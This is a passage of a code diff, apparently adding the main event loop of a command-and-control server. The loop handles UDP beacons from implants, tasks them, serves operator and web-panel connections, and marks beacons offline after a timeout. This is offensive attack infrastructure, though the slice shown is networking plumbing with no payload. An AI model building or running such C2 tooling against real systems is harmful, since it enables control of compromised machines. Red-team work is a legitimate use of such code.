+                        let info_opt = udp_recv(udp_raw, mut rx, 4096)
+                        match info_opt {
+                            .Some(info) => {
+                                let pkt = rx.view_of()[0..info.len]
+                                let src = info.addr.text()
+                                handle_packet(mut beacons, mut tasks, mut clients, mut events, psk, pkt, src, now)
+                            },
+                            .None => break,
+                        }
+                    }
+                } else if tok == 2 {
+                    loop {
+                        let acc = tcp_accept(listen_raw)
+                        match acc {
+                            .Some(fd) => {
+                                let c = OpConn {
+                                    fd,
+                                    inbox: std.bytes.Bytes.with_capacity(4096),
+                                    outbox: std.bytes.Bytes.with_capacity(4096),
+                                    authed: false,
+                                    user: "".clone(),
+                                    closing: false,
+                                }
+                                clients.push(c)
+                                let cidx = clients.len() - 1
+                                let token = std.sys.Token { raw: 1_000_000u64 + fd.to_u64() }
+                                let _ = std.sys.Poll.register(mut poll, fd, token, std.sys.Interest.of(.Readable)) catch { _ => () }
+                                let _ = cidx
+                            },
+                            .None => break,
+                        }
+                    }
+                } else if tok == 3 {
+                    loop {
+                        let acc = tcp_accept(web_listen_raw)
+                        match acc {
+                            .Some(fd) => {
+                                let h = HttpConn {
+                                    fd,
+                                    inbox: std.bytes.Bytes.with_capacity(8192),
+                                    outbox: std.bytes.Bytes.with_capacity(8192),
+                                    processed: false,
+                                    closing: false,
+                                }
+                                http_conns.push(h)
+                                let token = std.sys.Token { raw: 2_000_000u64 + fd.to_u64() }
+                                let _ = std.sys.Poll.register(mut poll, fd, token, std.sys.Interest.of(.Readable)) catch { _ => () }
+                            },
+                            .None => break,
+                        }
+                    }
+                } else if tok >= 2_000_000u64 {
+                    let fd = (tok - 2_000_000u64).to_i32()
+                    let hi_opt: Option<u64> = .None
+                    for i in 0..http_conns.len() {
+                        if http_conns[i].fd == fd { hi_opt = .Some(i) }
+                    }
+                    if hi_opt is .Some(hi) {
+                        next_task_id = read_http(mut http_conns, hi, users, mut beacons, mut tasks, mut events, mut clients, mut tokens, next_task_id, now, index_html)
+                    }
+                } else if tok >= 1_000_000u64 {
+                    let fd = (tok - 1_000_000u64).to_i32()
+                    let ci_opt: Option<u64> = .None
+                    for i in 0..clients.len() {
+                        if clients[i].fd == fd { ci_opt = .Some(i) }
+                    }
+                    if ci_opt is .Some(ci) {
+                        next_task_id = read_client(mut clients, ci, users, mut beacons, mut tasks, mut events, next_task_id, now)
+                    }
+                }
+            }
+            // update KCP sessions and send pending datagrams
+            for i in 0..beacons.len() {
+                let outs = c2.kcp.update(mut beacons[i].kcp, now)
+                if outs.len() > 0 {
+                    let addr_opt: Option<std.sys.SocketAddr> = try { .Some(std.sys.SocketAddr.parse(beacons[i].addr)?) } catch { _ => .None }
+                    if addr_opt is .Some(addr) {
+                        for d in outs {
+                            let pkt = c2.wire.pack(psk, beacons[i].session_id, d.view_of()) catch { _ => Vec.new<u8>() }
+                            if pkt.len() > 0 {
+                                let _ = udp_send(udp_raw, addr, pkt)
+                            }
+                        }
+                    }
+                }
+            }
+            // offline detection
+            for i in 0..beacons.len() {
+                if beacons[i].registered && beacons[i].online {
+                    let timeout = beacons[i].sleep_ms.to_u64() * 3u64 + 15_000u64
+                    if now.to_u64() > beacons[i].last_seen.to_u64() + timeout {
+                        beacons[i].online = false
+                        let ev = "offline ${beacons[i].id} ${beacons[i].hostname}"
+                        emit_event(mut events, mut clients, ev)
+                    }
+                }
+            }
+            // flush operator output and remove closing clients
+            for i in 0..clients.len() {
+                if clients[i].outbox.len() > 0 {
+                    let ok = flush_conn(mut clients[i])
+                    if !ok {
+                        clients[i].closing = true
+                    }
+                }
+            }
+            let i: u64 = 0
+            while i < clients.len() {
+                if clients[i].closing && clients[i].outbox.len() == 0 {
+                    let fd = clients[i].fd
+                    let _ = std.sys.Poll.deregister(mut poll, fd) catch { _ => () }
+                    close_raw(fd)
+                    let _removed: Option<OpConn> = try { .Some(clients.remove(i)?) } catch { _ => .None }
+                } else {
+                    i += 1
+                }
+            }
+            // flush HTTP responses and close finished connections
+            for i in 0..http_conns.len() {
+                if http_conns[i].outbox.len() > 0 {
+                    let ok = flush_http(mut http_conns[i])
+                    if !ok { http_conns[i].closing = true }
+                } else if http_conns[i].processed {
+                    http_conns[i].closing = true
+                }
+            }
+            let hi: u64 = 0
+            while hi < http_conns.len() {
+                if http_conns[hi].closing && http_conns[hi].outbox.len() == 0 {
+                    let fd = http_conns[hi].fd
+                    let _ = std.sys.Poll.deregister(mut poll, fd) catch { _ => () }
+                    close_raw(fd)
+                    let _removed: Option<HttpConn> = try { .Some(http_conns.remove(hi)?) } catch { _ => .None }
+                } else {
+                    hi += 1
+                }
+            }
+        }
+    }
+}
